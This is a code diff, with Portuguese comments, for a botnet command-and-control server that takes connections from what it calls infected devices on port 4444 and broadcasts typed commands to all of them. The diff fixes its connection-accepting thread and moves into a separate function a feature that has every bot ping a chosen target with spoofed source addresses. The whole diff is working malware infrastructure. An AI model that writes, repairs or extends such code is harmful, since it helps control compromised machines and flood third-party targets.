@@ -1,4 +1,5 @@
 # Envia os comandos aos dispositivos infectados
+#manter o código com comentários
 
 import socket
 import threading
@@ -10,6 +11,7 @@ from concurrent.futures import ThreadPoolExecutor
 conexoes = []
 enderecos = []
 
+# Função para aceitar conexões dos dispositivos infectados
 def handleClient(conn, addr):
     print(f"Conexão recebida de {addr[0]}:{addr[1]}")
     conexoes.append(conn)
@@ -29,6 +31,12 @@ def handleClient(conn, addr):
         enderecos.remove(addr)
         print(f"Conexão encerrada de {addr[0]}:{addr[1]}")
 
+def aceitarConexoes(server):
+    while True:
+        conn, addr = server.accept()
+        threading.Thread(target=handleClient, args=(conn, addr)).start()
+
+# Função para estabelecer a conexão e enviar comandos aos dispositivos infectados
 def main():
     host = '0.0.0.0'
     port = 4444
@@ -39,7 +47,7 @@ def main():
     print(f"Servidor de comando e controle iniciado em {host}:{port}")
 
     #Thread para aceitar conexões
-    threading.Thread(target="aceitarConexoes", args=(server,)).start()
+    threading.Thread(target=aceitarConexoes, args=(server,)).start()
 
     while True:
         comando = input("comando: ")
@@ -58,25 +66,36 @@ def main():
             count = int(comando.split()[3])
             interval = int(comando.split()[5])
             timeout = int(comando.split()[7])
-
             scanNetwork(alvo)
-            
-            with ThreadPoolExecutor() as executor:
-                futures = []
-                for addr in enderecos:
-                    future = executor.submit(ping, alvo, count=count, interval=interval, source=addr[0], timeout=timeout)
-                    futures.append(future)
 
-                for future in futures:
-                    try:
-                        resposta = future.result()
-                        print(f"Ping para {alvo}: {resposta.packets_received}/{resposta.packets_sent} pacotes recebidos, tempo médio de resposta: {resposta.avg_rtt} ms")
-                    except:
-                        print(f"Erro ao enviar ping para {alvo}")
-                    break
+            pingDevice(comando, alvo, count, interval, timeout)
+
         for conn in conexoes:
             try:
                 conn.send(comando.encode())
             except:
                 print(f"Erro ao enviar comando para {enderecos[conexoes.index(conn)][0]}:{enderecos[conexoes.index(conn)][1]}")
 
+def pingDevice(comando, alvo, count, interval, timeout):
+    if comando.split()[8] == "/all":        
+        # Envia pings para o alvo usando múltiplos endereços de origem
+        with ThreadPoolExecutor() as executor:
+            futures = []
+            for addr in enderecos:
+                future = executor.submit(ping, alvo, count=count, interval=interval, source=addr[0], timeout=timeout)
+                futures.append(future)
+    
+                for future in futures:
+                    try:
+                        resposta = future.result()
+                        print(f"Ping para {alvo}: {resposta.packets_received}/{resposta.packets_sent} pacotes recebidos, tempo médio de resposta: {resposta.avg_rtt} ms")
+                    except:
+                        print(f"Erro ao enviar ping para {alvo}")
+                        break
+    else:
+                    # Envia pings para o alvo usando o primeiro endereço de origem
+                    try:
+                        resposta = ping(alvo, count=count, interval=interval, source=comando.split()[8], timeout=timeout)
+                        print(f"Ping para {alvo}: {resposta.packets_received}/{resposta.packets_sent} pacotes recebidos, tempo médio de resposta: {resposta.avg_rtt} ms")
+                    except:
+                        print(f"Erro ao enviar ping para {alvo}")
